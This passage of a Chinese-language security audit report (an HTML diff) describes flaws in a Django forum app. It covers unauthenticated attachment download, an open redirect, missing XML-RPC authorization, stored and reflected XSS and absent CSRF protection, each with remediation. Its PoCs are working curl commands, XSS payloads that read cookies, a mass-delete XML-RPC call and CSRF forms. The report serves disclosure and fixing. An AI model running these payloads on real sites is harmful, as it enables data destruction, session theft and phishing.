+          <div class="detail"><strong>Impact:</strong> 任意匿名用户可枚举 attachment id（自增整数）下载站内全部附件原文（包括属于私有目录/未公开主题的文件、用户间分享的资料），无需任何权限；下载会递增 dtimes 计数。响应体直接来自文件原始字节、Content-Type 由扩展名猜测，若上传链可上传 .html/.svg 等同源文件，本端点又成为存储型 XSS 托管面。</div>
+          <div class="detail"><strong>PoC:</strong><pre>**前置条件**：无认证要求；仅需知道/遍历附件 id。
+
+```bash
+# 匿名枚举下载附件（无需 Cookie）
+for id in $(seq 1 50); do
+  code=$(curl -s -o /tmp/att_$id -w '%{http_code}' \
+    "http://<TARGET>/ydata/attachment/$id/download/")
+  size=$(stat -c%s /tmp/att_$id 2>/dev/null)
+  echo "$id -> $code ($size bytes)"
+done
+
+# 观察响应头：Content-Type 由后缀猜测，Content-Disposition 带原始文件名
+curl -sI 'http://<TARGET>/ydata/attachment/1/download/'
+```
+
+**预期效果**：200 且返回真实文件内容（Content-Length: <size>），带 `Content-Disposition: attachment; filename*=UTF-8''<原文件名>`；dtimes 被递增。
+
+**对照验证（本次已执行）**：
+```
+GET /ydata/uploadsf/1/      -> 302 Location: /account/login/?next=/ydata/uploadsf/1/   # 有 @login_required
+GET /ydata/attachment/999999/ -> 404 Django debug 页，body: "No Attachment matches the given query."  # 无认证，已进入模型查询
+```
+同一视图函数 download_attachment 无任何装饰器，与 upload_single_file 的 302 形成直接对比。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe 只读 GET（路由/鉴权行为对照）+ code_review] GET /ydata/uploadsf/1/ -> 302，Location: /account/login/?next=/ydata/uploadsf/1/（该视图有 @login_required）；GET /ydata/attachment/999999/ -> 404，body 为 Django 调试页且错误为 "No Attachment matches the given query."，说明匿名请求已进入 show_attachment 的 get_object_or_404 模型查询，无任何认证拦截；GET /ydata/attachment/1/ 同样 404 "No Attachment matches the given query."（测试库无附件记录）。download_attachment 本身未被探测：http_probe 的状态变更保护规则拒绝了 /ydata/attachment/\d+/download/ 路径（因该 GET 会改 dtimes 并写库），因此其可利用性基于代码核对（views.py:117 无装饰器、urls.py:9 直接映射）。</div>
+          <div class="screenshot"><img src="code_evidence/download_attachment_no_auth_vs_uploadsf_302.png（无浏览器截图工具；以 http_probe 状态码对照为动态证据，建议人工复核）" alt="http_probe 对照：/ydata/uploadsf/1/ 返回 302 跳登录，/ydata/attachment/999999/ 返回 404 已入模型查询（无认证）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: code_evidence/download_attachment_no_auth_vs_uploadsf_302.png（无浏览器截图工具；以 http_probe 状态码对照为动态证据，建议人工复核）</p>'"><p>http_probe 对照：/ydata/uploadsf/1/ 返回 302 跳登录，/ydata/attachment/999999/ 返回 404 已入模型查询（无认证）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 给 show_attachment / download_attachment 加上 @login_required；2) 下载前做归属/可见性检查：
+```python
+if a.user != request.user and not a.topic.catalog.has_access(request.user):
+    return HttpResponseForbidden(...)
+```
+3) 统一 `Content-Type: application/octet-stream` 并强制 attachment，避免同源渲染上传内容；4) 上传时做扩展名/内容类型白名单校验（目前 upload_single_file 完全未校验扩展名，且 fl.name 直接拼入保存路径）；5) 用不可枚举的随机 token 代替自增 id；6) 用 request.META.get('HTTP_USER_AGENT','') 避免 KeyError 导致 500。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="open_redirect" data-status="not_executed">
+          <div class="card-header">
+            <span class="fid">F-007</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (5.3)</span>
+            <span class="status-badge" style="background:#dc2626">❌ Not Tested</span>
+            <span class="category-tag">open_redirect</span>
+          </div>
+          <h3>logout/login 的 next 参数未校验 → 开放重定向</h3>
+          <p class="summary">app/account/views.py 的 logout 视图直接取 request.GET.get('next') 并作为 HttpResponseRedirect 目标，未做任何主机/方案校验，构成典型的开放重定向。同一文件登录成功后也直接用先前存入 session 的 request.GET.get('next') 做重定向（第 44、:38 行），同样未校验。因为站点使用自研登录流程且 next 被存入 session，攻击者可预先投递诱惑 URL。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 5.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 钓鱼：攻击者可构造 `/account/logout/?next=http://evil.example/ylinux-login` 之类的 URL，使受害者从可信的 ylinux 域名被自动跳转到攻击者站点（可在该站点伪装登录页收集凭据）。登录后的 next 重定向同样无校验，可把用户被静默带到外部域名。</div>
+          <div class="detail"><strong>PoC:</strong><pre>**前置条件**：无（logout 视图无 @login_required）。
+
+```bash
+# 1) 直接请求 logout 并观察 Location 头中是否回了外部域名
+curl -s -i 'http://<TARGET>/account/logout/?next=http://evil.example/ylinux-login' | head -20
+# 预期：302 Found
+#       Location: http://evil.example/ylinux-login
+
+# 2) 登录场景：先拿登录页把 next 写入 session，再提交登录
+curl -s -c c.txt 'http://<TARGET>/account/login/?next=http://evil.example/ylinux-login' > /dev/null
+curl -s -b c.txt -c c.txt -i -X POST 'http://<TARGET>/account/login/' \
+     -d 'username=<USER>&password=<PASSWORD>' | head -20
+# 预期：302 Location: http://evil.example/ylinux-login
+```
+
+**预期效果**：Location 头以非本站域名开头，浏览器会跟随跳转而无需受害者确认。
+
+**代码依据**：`previous_url` 直接来自 `request.GET.get('next')`，未用 `django.utils.http.url_has_allowed_host_and_scheme` / `is_safe_url` 校验是否同源；login 视图的 `login_redirect_url` 同理。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review；未执行动态验证（需向 logout 发起请求，会清除会话状态；保守起见仅静态核对）] 已核对 app/account/views.py:55-60 与 :44/:38 的完整代码：next 参数未经 is_safe_url 等任何校验即用作 HttpResponseRedirect 的目标。未发动态请求（logout 会修改会话状态）。未拦截的重定向目标在实际部署下取决于 Django 的 HttpResponseRedirect 行为——旧版 Django 不会拦截外域 URL。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 使用 Django 的 `django.utils.http.is_safe_url(next, host=request.get_host())`（或 url_has_allowed_host_and_scheme）校验后再重定向，否则回退到 '/'；对所有 `next` / `redirect` 参数统一做白名单校验（只允许相对路径或本站域名）。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-008</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.3)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>XML-RPC 方法只验身份不验权限：任何普通用户可删除/编辑全站任意主题</h3>
+          <p class="summary">settings.py:164-174 注册的 XML-RPC 方法均通过 lib/ylinux_xmlrpc.py 的 has_auth(user, passwd) 仅做面口令验证，返回值仅是 True/False，根本不区分用户权限等级。delete_topic(id, user, passwd) 不校验 topic.user 是否为请求者；delete_all_topic 不要求 is_staff/is_superuser，任何普通用户均可删除全站主题；edit_topic 同样可编辑任意他人主题。端点 /xmlrpc/ 由 urls.py:47 注册且做了 @csrf_exempt，已用只读 GET 证实其对外返回 200。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:H/A:H</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>High — 服务完全不可用</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意一个普通注册用户只需通过 XML-RPC 提交自己的账号口令，即可：（1）`delete_all_topic` 清空全站所有主题（Topic.objects.all().delete()）；（2）`delete_topic` 删除任意其他用户的主题及其全部回复；（3）`edit_topic` 修改任意其他用户主题的标题与正文。属于认证未授权（仅验证身份、未验证权限与所有权），可导致整站内容被未授权删除/篡改。</div>
+          <div class="detail"><strong>PoC:</strong><pre>**前置条件**：一个普通激活账号的 `username/password`（无需管理员）；只需能访问 /xmlrpc/。
+
+```bash
+# 发现可用方法（匿名，证实 /xmlrpc/ 已对外暴露）
+curl -s 'http://<TARGET>/xmlrpc/' | grep -i xmlrpc  | head
+
+# 以普通用户身份删除任意他人的主题（id=1），无所有权检查
+curl -s -X POST 'http://<TARGET>/xmlrpc/' \
+  -H 'Content-Type: text/xml' \
+  --data-binary '<?xml version="1.0"?>
+<methodCall><methodName>delete_topic</methodName><params>
+ <param><value><int>1</int></value></param>
+ <param><value><string><USER></string></value></param>
+ <param><value><string><PASSWORD></string></value></param>
+</params></methodCall>'
+
+# 清空全站所有主题（一条调用即可毁掉站点内容）
+curl -s -X POST 'http://<TARGET>/xmlrpc/' \
+  -H 'Content-Type: text/xml' \
+  --data-binary '<?xml version="1.0"?>
+<methodCall><methodName>delete_all_topic</methodName><params>
+ <param><value><string><USER></string></value></param>
+ <param><value><string><PASSWORD></string></value></param>
+</params></methodCall>'
+```
+
+**预期效果**：返回 `<boolean>1</boolean>`；对应主题/全站主题被删除（Topic.posts.all().delete() + topic.delete()）。
+
+**验证注意**：`delete_all_topic` 为破坏性操作，本次未实际执行。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe（证实 /xmlrpc/ 端点对外暴露）+ code_review（逐方法核对授权逻辑）；未执行写/删操作（破坏性）] http_probe: GET /xmlrpc/ -> 200, content-type text/html，body 为 xmlrpc_get.html 模板（标题 "XML-RPC Service"），证实 django_xmlrpc 的 handle_xmlrpc 端点已对外可访问。代码核对：lib/ylinux_xmlrpc.py:39-45 has_auth 仅返回 bool（authenticate 结果），:47-58 delete_topic、:60-69 delete_all_topic、:168-185 edit_topic 均无所有权/管理员校验。未执行动态调用（删除操作为破坏性，按规则不执行）。</div>
+          <div class="screenshot"><img src="code_evidence/xmlrpc_missing_authorization.png（无浏览器工具；以 http_probe 结果 + 源码证据代替，建议人工复核）" alt="GET /xmlrpc/ 返回 200（端点暴露）+ lib/ylinux_xmlrpc.py:39-69 仅认证不授权" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: code_evidence/xmlrpc_missing_authorization.png（无浏览器工具；以 http_probe 结果 + 源码证据代替，建议人工复核）</p>'"><p>GET /xmlrpc/ 返回 200（端点暴露）+ lib/ylinux_xmlrpc.py:39-69 仅认证不授权</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 在 XML-RPC 层增加管理员/所有权校验：delete_all_topic 必须要求 `user.is_superuser`；delete_topic / edit_topic 必须校验 `topic.user.username == user` 或 `user.has_perm('ydata.delete_topic')`；2) 将 has_auth 返回 user 对象而不是 bool，以便做后续授权判断；3) 移除高风险的 delete_all_topic 方法；4) 为 XML-RPC 补充速率限制与调用审计；5) 把 XMLRPC_DEBUG 关掉（会 print request.raw_post_data，把用户口令写进日志）。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="xss" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-009</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.2)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>Topic 正文 Markdown 未传 safe_mode 且模板 |safe 输出 → 存储型 XSS</h3>
+          <p class="summary">Topic 正文通过 `Topic.save_file()` 落盘，其中使用 `Markdown(extensions=['fenced_code']).convertFile(...)` 且 **未传 safe_mode**（仅 Post.save() 的 markdown 分支传了 safe_mode='escape'，见 models.py:256），Markdown 库默认 safe_mode=False 会保留原始 HTML。生成的 .html 文件随后在 templates/wiki/topic.html:54 以 `{{ topic.body_html|safe }}` 原样输出，形成存储型 XSS。AddTopicForm.save()/EditTopicForm.save() 直接把 request.POST['text'] 传给 save_file()。即使选择了 markup=markdown，Topic 路径也不受 safe_mode 保护。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.2/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:U/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 存储型 XSS：任何有发帖权限的普通用户发布一个含原始 HTML 的主题，即可在该主题页面永久植入脚本（影响所有浏览者，含管理员），窃取无 HttpOnly 的会话 Cookie 与 CSRF token，进而接管账号。</div>
+          <div class="detail"><strong>PoC:</strong><pre>**前置条件**：一个已注册且激活的普通账号，且有一个对其开放（catalog.has_access）的 catalog id。
+
+```bash
+# 1) 登录
+curl -s -c cookies.txt -X POST http://<TARGET>/account/login/ \
+     -d 'username=<USER>&password=<PASSWORD>' -o /dev/null
+
+# 2) 发一个正文为 script 标签的主题
+curl -s -b cookies.txt -X POST 'http://<TARGET>/wiki/add/topic/<CATALOG_ID>/' \
+  --data-urlencode 'catalog=<CATALOG_ID>' \
+  --data-urlencode 'name=xss-topic' \
+  --data-urlencode 'markup=markdown' \
+  --data-urlencode 'text=<script>alert(document.cookie)</script>' \
+  -o /dev/null -w '%{http_code} %{redirect_url}\n'
+
+# 3) 受害者打开新主题（页面里 {{ topic.body_html|safe }}），脚本执行
+#    http://<TARGET>/wiki/topic/<NEW_TOPIC_ID>/
+
+# 也可以直接拉出服务端生成的 html 文件（目录列表已开放，见 F-002）
+curl -s 'http://<TARGET>/ymedia/ydata/topics/<NEW_TOPIC_ID>.html'
+```
+
+**预期效果**：步骤 2 返回 302 到新主题；步骤 3 页面渲染时弹窗/外传 Cookie。
+
+**为什么能绕过**：`Topic.save_file()`（models.py:198-200）调用 `Markdown(extensions=['fenced_code']).convertFile(...)` 时 **未传 safe_mode**（lib/markdown/__init__.py:188 默认 `safe_mode = False`），因此正文中的原始 `<script>` 完整写入 `body_html_path`（.html 文件），而 `templates/wiki/topic.html:54` 用 `{{ topic.body_html|safe }}` 原样输出。`ylinux_text_filter` 只做 `[附件:ID]` 类占位替换，不负责 HTML 转义。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（跨文件核对 Topic.save_file → body_html 文件 → 模板 |safe）；未执行登录后写操作验证] 已核对完整污点链：app/ydata/forms.py:97-98 把 cleaned_data['text'] 交给 topic.save_file()；app/ydata/models.py:198-200 调 Markdown.convertFile 时未传 safe_mode（lib/markdown/__init__.py:188 默认 `safe_mode = False`）；app/ydata/models.py:153-157 body_html_path 指向 ymedia/ydata/topics/<id>.html；templates/wiki/topic.html:54 以 `{{ topic.body_html|safe }}` 输出。已用 http_probe 证实 /ymedia/ 目录列表开放（F-002），生成的 .html 可直接下载。未执行动态 PoC（需登录后 POST，规则禁止写请求）。</div>
+          <div class="screenshot"><img src="code_evidence/topic_save_file_no_safe_mode.png（无浏览器截图工具；以源码证据代替，建议人工复核）" alt="app/ydata/models.py:198-200 无法 safe_mode 的 Markdown.convertFile + templates/wiki/topic.html:54 的 |safe" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: code_evidence/topic_save_file_no_safe_mode.png（无浏览器截图工具；以源码证据代替，建议人工复核）</p>'"><p>app/ydata/models.py:198-200 无法 safe_mode 的 Markdown.convertFile + templates/wiki/topic.html:54 的 |safe</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) `Topic.save_file()` 中统一使用 `Markdown(safe_mode='escape', extensions=['fenced_code']).convertFile(...)`（或 `safe_mode='remove'`）；2) 对生成的 body_html 再做 bleach 白名单清洗；3) 输出层去掉 `|safe`；4) 会话 Cookie 加 HttpOnly（app/sessions/middleware.py:37）；5) 把 ymedia/ 目录从 web 根下移出（见 F-002，生成的 .html 文件可直接被下载调试）。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="csrf" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-010</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">csrf</span>
+          </div>
+          <h3>全站无 CSRF 防护（未启用 CsrfViewMiddleware，写接口可被跨站伪造）</h3>
+          <p class="summary">settings.py 的 MIDDLEWARE_CLASSES 中没有任何 CSRF 中间件（无 django.middleware.csrf.CsrfViewMiddleware，也无旧版 CsrfResponseMiddleware/CsrfMiddleware），全项目只有一个模板写了 `{% csrf_token %}`（无中间件时不报销）。因此所有状态变更接口（manage_topic 删/隐藏主题、editPostAJAX、del_post、admin 管理操作、logout 等）均无 CSRF 防护。更糟的是这些写操作多数同时接受 GET（app/wiki/urls.py:34-38），使 CSRF 可以利用 <img> 零交互完成。已用 http_probe 核对 /account/login/ 渲染出的 POST 表单里确实无 csrfmiddlewaretoken 隐藏域。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:H/A:L</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>Low — 服务性能下降或部分中断</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任何站点都能通过自动提交表单伪造受害者已登录会话向 ylinux 发起写操作：删除/隐藏/移入回收站主题（/wiki/topic/<id>/delete/）、删除回复、修改任意回复正文、登出、群发邮件（/admin/user/email2all/、/admin/push_news/）等。这些写路由多数同时接受 GET，CSRF 甚至可用 <img src> 零交互完成。另外登录表单本身也无 token，在存在会话固定/强制登录类缺陷时可被配合利用。</div>
+          <div class="detail"><strong>PoC:</strong><pre>**前置条件**：受害者已登录 ylinux（存在会话 Cookie），且访问攻击者控制的页面。
+
+**PoC 1（无需表单，纯 GET）**：
+```html
+<!-- 托管在攻击者站点 -->
+<img src="http://<TARGET>/wiki/topic/<VICTIM_TOPIC_ID>/delete/">
+```
+受害者的 Cookie 会自动随请求发送（Django 1.x 无 SameSite），`manage_topic` 只校验 `topic.user != request.user`，而请求以受害者身份发出 → 主题及全部回复被删除。
+
+**PoC 2（跨站自动提交表单）**：
+```html
+<form id=f action="http://<TARGET>/wiki/post/<POST_ID>/editAJAX/" method="post" target=_blank>
+  <input name=body value="CSRF篡改的内容">
+</form>
+<script>document.forms[0].submit()</script>
+```
+
+**PoC 3（登出）**：`<img src="http://<TARGET>/account/logout/?next=/wiki/index">`
+
+**本次已执行的动态验证**：
+```
+GET /account/login/ -> 200，渲染出的表单为
+  <form action="/account/login/" method="post"> ... </form>
+>>> 无 <input type="hidden" name="csrfmiddlewaretoken" ...>，证实 CSRF 中间件未生效（如果启用了 CsrfViewMiddleware，render_to_response 上下文会注入 csrf_token 且需显式 {% csrf_token %}，但中间件缺失本身已由 settings.py 确认）。
+```
+注：/wiki/topic/<id>/delete/ 的 GET 可达性未实际探测（http_probe 状态变更保护规则拒绝了该路径）；其可 GET 触发由 app/wiki/urls.py:34 路由与 manage_topic 实现（无 request.method 判定）确认。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe（/account/login/ 表单 HTML）+ code_review（settings.py 中间件清单、全项目 csrf 搜索、url 配置）] http_probe: GET /account/login/ -> 200，渲染出的登录表单为 `<form action="/account/login/" method="post">`，仅含 username/password/submit 三个 input，无 csrfmiddlewaretoken 隐藏域；同样与 settings.py:98-104 中 MIDDLEWARE_CLASSES 无 CsrfViewMiddleware 一致。全项目搜 csrf 仅 4 处命中（lib/django_xmlrpc/views.py:50/52/73 的 csrf_exempt、templates/wiki/ajax_add_topic.html:56 的 {% csrf_token %}）。未构造第三方页面做跨站动态验证（需已登录浏览器 + 跨站环境）。</div>
+          <div class="screenshot"><img src="code_evidence/csrf_middleware_missing_and_login_form_no_token.png（无浏览器截图工具；以 http_probe 响应体 + settings.py 证据代替，建议人工复核）" alt="GET /account/login/ 表单无 csrfmiddlewaretoken；settings.py:98-104 MIDDLEWARE_CLASSES 无 CsrfViewMiddleware" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: code_evidence/csrf_middleware_missing_and_login_form_no_token.png（无浏览器截图工具；以 http_probe 响应体 + settings.py 证据代替，建议人工复核）</p>'"><p>GET /account/login/ 表单无 csrfmiddlewaretoken；settings.py:98-104 MIDDLEWARE_CLASSES 无 CsrfViewMiddleware</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 将 `django.middleware.csrf.CsrfViewMiddleware` 加入 MIDDLEWARE_CLASSES（旧版可用 `CsrfResponseMiddleware`）；2) 所有 POST 表单模板加 `{% csrf_token %}`（目前全项目只有 templates/wiki/ajax_add_topic.html:56 一个），AJAX 请求通过 X-CSRFToken 头携带；3) 所有写操作强制 `require_POST`（目前 del_topic/hidden_topic/recycled_topic 等均可用 GET 触发）；4) 会话 Cookie 加 `SameSite=Lax/Strict`；5) 移除 lib/django_xmlrpc/views.py:73 的 csrf_exempt。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="xss" data-status="not_executed">
+          <div class="card-header">
+            <span class="fid">F-011</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (4.6)</span>
+            <span class="status-badge" style="background:#dc2626">❌ Not Tested</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>附件上传接口将未转义的文件名拼入 JS 响应（反射型 XSS）</h3>
+          <p class="summary">app/ydata/views.py 的 upload_single_file 将上传文件名 f.name 直接拼进 `<script>` 块内的 JS 字符串并作为 HttpResponse（默认 text/html）返回，未做 HTML/JS 转义（无 escapejs）。文件名中若含双引号与 `</script>` 即可突破字符串与脚本上下文，在响应 HTML 中执行任意脚本。同样的问题存在于 app/ylab/views.py:32-33（用 attachment.name 拼 innerHTML，且该视图无任何认证）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 4.6/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:U/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 已登录用户可构造特制文件名，使附件上传接口的响应（Content-Type: text/html）中出现闭合 script 的 payload，在浏览器中执行脚本；结合未设 HttpOnly 的会话 Cookie 可导致会话窃取。同样的未转义文件名还会进入 Attachment.name 并在附件列表/展示模板中输出（若那些模板未转义则同样形成存储型 XSS）。</div>
+          <div class="detail"><strong>PoC:</strong><pre>**前置条件**：任意已登录（激活）账号；一个存在的 topic id。
+
+```bash
+# 1) 登录
+curl -s -c c.txt -X POST http://<TARGET>/account/login/ \
+     -d 'username=<USER>&password=<PASSWORD>' -o /dev/null
+
+# 2) 上传一个文件名含引号 + 闭合 script 的附件
+printf 'x' > /tmp/payload
+curl -s -b c.txt -X POST 'http://<TARGET>/ydata/uploadsf/<TOPIC_ID>/' \
+  -F 'single_file=@/tmp/payload;filename=");</script><script>alert(document.cookie)</script>'
+
+# 预期响应（Content-Type: text/html）：
+# <script type="text/javascript">window.parent.AfterSubmit("1","");</script><script>alert(document.cookie)</script>",...);</script>
+# 浏览器解析后 alert 执行
+```
+
+**预期效果**：`window.parent.AfterSubmit(...)` 的 JS 字符串被引号闭合为 HTML 标签，后续新 `<script>` 被执行。
+
+**注意（不确定性）**：Django 1.3 的 `UploadedFile._set_name` 只做 `os.path.basename()`，不会剔除 `"`、`<`、`>`，因此引号可保留；若部署环境使用了额外文件名清洗中间件，则利用可能失效，需人工复核。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review；未执行动态上传验证（需登录后 POST，属写操作）] 已核对 app/ydata/views.py:40（f = req.FILES['single_file']）、:73（name=f.name）、:91-95（% 格式化到 <script>…AfterSubmit("%s",…)</script>）、:98（return HttpResponse(r)，默认 Content-Type text/html）。未执行上传 PoC。不确定性：Django 对 UploadedFile.name 是否做额外字符清洗未能在本仓库内验证（框架为外部依赖），已在 preconditions/描述中标注为 medium confidence。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 不要用字符串拼接构造 JS；改用 `django.utils.html.escape` 并对 JS 上下文使用 `json.dumps` 序列化每个参数（或 `escapejs` 过滤器）；2) 该端点应返回 `application/json` 而非 text/html（前端用 JSON.parse 处理）；3) 对上传文件名做白名单清洗（`django.utils.text.get_valid_filename`）后再存入 Attachment.name；4) 会话 Cookie 加 HttpOnly。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="xss" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-012</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.2)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>ylinux_text_filter 未转义 Attachment.name / Topic.name → 存储型 XSS（与 safe_mode 无关的独立根因）</h3>
+          <p class="summary">app/ydata/models.py 的 ylinux_text_filter 在处理 `[附件:ID]` / `[维科:ID]` / `[图片:ID]` 占位符时，把 Attachment.name、Topic.name 未转义地拼入 HTML 字符串（如 `u'<a href="%s" target="_blank">%s</a>' % (a.get_absolute_url(), a.name)`，未调用 escape）。Attachment.name 就是上传文件名（完全用户可控），Topic.name 是用户可控的主题标题。该 filter 作为 Markdown 转换的 myfilter 被调用，结果存入 body_html 后由模板以 `|safe` 原样输出（templates/wiki/post.html:12）。因此只需上传一个带 payload 文件名的附件，再在正文中写 `[附件:ID]`，即可把任意 HTML 注入到所有浏览该帖的页面。这是与 F-003/F-009（markup/safe_mode 问题）不同的根因：这里即使 safe_mode 生效也无法防护，因为原始 HTML 标签是 filter 自己生成的。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.2/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:U/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 存储型 XSS：攻击者上传一个文件名包含 HTML/JS 的附件，再在任意主题/回复正文里写入 `[附件:ID]`（或 `[图片:ID]`）。渲染后的 body_html 含未转义的 `<a href="...">payload</a>`，在任何浏览该帖子（包括管理员）的浏览器里执行。同样，:426 处把 Topic.name（普通用户可控的标题）未转义拼入 HTML，亦为同类缺陷。</div>
+          <div class="detail"><strong>PoC:</strong><pre>**前置条件**：任意已登录账号（上传需 @login_required），并有发帖/回帖权限。
+
+```bash
+# 1) 登录
+curl -s -c c.txt -X POST http://<TARGET>/account/login/ \
+     -d 'username=<USER>&password=<PASSWORD>' -o /dev/null
+
+# 2) 上传一个恶意文件名的附件（得到 attachment id，假定为 42）
+printf 'x' > /tmp/f
+curl -s -b c.txt -X POST 'http://<TARGET>/ydata/uploadsf/<TOPIC_ID>/' \
+  -F 'single_file=@/tmp/f;filename=<img src=x onerror=alert(document.cookie)>'
+
+# 3) 在任意主题/回复正文引用该附件
